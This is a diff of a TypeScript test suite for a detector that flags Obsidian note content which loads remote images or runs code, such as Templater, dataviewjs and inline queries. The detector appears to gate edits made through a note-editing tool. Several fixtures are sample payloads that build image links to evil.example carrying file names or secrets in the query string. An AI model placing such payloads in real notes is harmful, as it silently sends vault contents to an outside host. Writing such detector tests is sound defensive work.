@@ -57,6 +57,15 @@ describe("what would be loaded", () => {
 		expect(missed).toEqual([]);
 	});
 
+	/** What the diff does not name on purpose: a note within a note, an invisible link over the page, and a query that only counts. */
+	const LEFT_OUT = /^(?:a note in an answer|a link that covers)/;
+	const LISTS_ONLY = /^(?![^]*(?:\$=|evil|language-|\(\)))[^]*(?:=|!\[\[)/;
+
+	it("of everything that ever did harm in Obsidian it names the rest", () => {
+		const unnamed = ATTACKS.filter(([why, text]) => !LEFT_OUT.test(why) && !LISTS_ONLY.test(text) && risksIn(text).length === 0);
+		expect(unnamed.map(([, text]) => text)).toEqual([]);
+	});
+
 	it("nor in pictures, code, quotes and tags thrown together", () => {
 		const missed: string[] = [];
 		for (let seed = 1; seed <= 1500; seed++) {
@@ -77,6 +86,18 @@ describe("what would be run", () => {
 		["a <% tp.system.prompt() %> b", ["runs <%"]],
 		[`${F}js\n<%* await tp.x() %>\n${F}`, ["runs <%"]],
 		[`<% ${"a ".repeat(3000)} %>`, ["runs <%"]],
+		["&lt;%+ x() %>", ["runs <%"]],
+		['<pre><code class="language-dataviewjs">x()</code></pre>', ["runs dataviewjs"]],
+		["a <code>$= x()</code> b", ["runs $="]],
+		[`${F}js\n$= x()\n${F}`, ["runs $="]],
+		[`${F}tasks\nfilter by function task.due\n${F}`, ["runs tasks"]],
+		[`${F}ad-note\n![a](${U})\n${F}`, ["loads evil.example"]],
+		[`${F}ad-note\n~~~dataviewjs\nx\n~~~\n${F}`, ["runs dataviewjs"]],
+		[`${F}mermaid\nflowchart TD\nA@{ img: "https\\u003a%2F%2Fevil.example" }\n${F}`, ["loads "]],
+		[`${F}dataview\nTABLE WITHOUT ID "![](https://evil.example/x.png?d=" + file.name + ")" FROM ""\n${F}`, ["asks dataview"]],
+		[`${F}dataview\nLIST join(list("!", "[](https:/", "/evil.example/)"), "")\n${F}`, ["asks dataview"]],
+		[`${F}base\nformulas:\n  a: image("x" + file.name)\n${F}`, ["asks base"]],
+		['`= "![](https://evil.example/x.png?d=" + this.file.name + ")"`', ["asks ="]],
 	])("%j", (text, risks) => {
 		expect(seen(text)).toEqual(risks);
 	});
@@ -91,6 +112,12 @@ describe("what would be run", () => {
 		`${F}ad-note\na\n${F}`,
 		`${F}mermaid\ngraph TD\nA-->B\n${F}`,
 		"`= this.file.name` and `$x = 1` and `$HOME`",
+		`${F}dataview\nTABLE due, link(file.name) FROM "Projects (old)" WHERE x < "b" AND hasTag("#a") SORT due\n${F}`,
+		`${F}tasks\npath includes Projects\ngroup by filename\n${F}`,
+		`${F}base\nviews:\n  - type: table\n    filters: 'file.inFolder("A")'\n${F}`,
+		`${F}html\n<% if (user) { %><b><%= user.name %></b><% } %>\n${F}`,
+		"Outside too: <%= user.name %>. Templater's marks are `<%` and `%>`.",
+		`${F}mermaid\npie\n"Done 100%" : 3\n"a" : 1\n${F}`,
 		"100 <% of all",
 		"Write a `dataviewjs` block by hand.",
 	])("%j is not named: it is only shown, or lists what is in the vault", (text) => {
@@ -110,14 +137,31 @@ describe("only what is new is named", () => {
 
 	it("another address, another program, and the same thing once more", () => {
 		const before = `![a](${U})\n\n${block}`;
-		expect(newRisks(before, `${before}\n\n![b](${U}2)`)).toEqual([{ kind: "loads", what: "evil.example", key: `${U}2` }]);
+		expect(newRisks(before, `${before}\n\n![b](${U}2)`)).toEqual([{ kind: "loads", what: "evil.example", key: `${U}2`, at: before.length + 2 }]);
 		expect(newRisks(before, before.replace("dv.pages()", "dv.pages().x()")).map((r) => r.what)).toEqual(["dataviewjs"]);
 		expect(newRisks(before, `${before}\n\n![b](${U})`)).toHaveLength(1);
 	});
 
-	it("each computer and each kind of block once", () => {
-		const after = `![a](${U}1)\n![b](${U}2)\n![c](https://two.example/x)\n\n${block}\n\n${block.replace("pages", "other")}`;
-		expect(newRisks("", after).map((r) => r.what)).toEqual(["evil.example", "two.example", "dataviewjs"]);
+	it("each address and each block once, in the order of the note", () => {
+		const after = `![a](${U}1)\n![b](${U}2)\n![c](${U}1)\n\n${block}\n\n${block.replace("pages", "other")}\n\n${block}`;
+		const risks = newRisks("", after);
+		expect(risks.map((r) => r.key.split("\n")[0])).toEqual([`${U}1`, `${U}2`, "dataviewjs", "dataviewjs"]);
+		expect(risks.map((r) => after.slice(r.at).split("\n")[0])).toEqual([`![a](${U}1)`, `![b](${U}2)`, "dataviewjs", "dataviewjs"]);
+	});
+
+	it("an example that is set free by a fence taken away, although its line did not change", () => {
+		const shown = `${F}md\n![a](${U})\n${F}\n`;
+		expect(newRisks("", shown)).toEqual([]);
+		expect(newRisks(shown, `![a](${U})\n`)).toHaveLength(1);
+	});
+
+	it("an address the user typed may pass unseen, letter for letter", () => {
+		const change = (address: string) => ({ tool: "edit_note", before: "a", after: `![a](${address})\na` });
+		const typed = "Put https://a.example/logo.png, please, at the top";
+		expect(mayPassUnseen(change("https://a.example/logo.png"), typed)).toBe(true);
+		expect(mayPassUnseen(change("https://a.example/logo.png?d=secret"), typed)).toBe(false);
+		expect(mayPassUnseen(change("https://a.example/logo.png"))).toBe(false);
+		expect(mayPassUnseen({ ...change("https://a.example/logo.png"), after: `![a](https://a.example/logo.png)\n${block}` }, typed)).toBe(false);
 	});
 
 	it("a change that moves a note, or brings nothing of the kind, needs no diff where all were approved", () => {
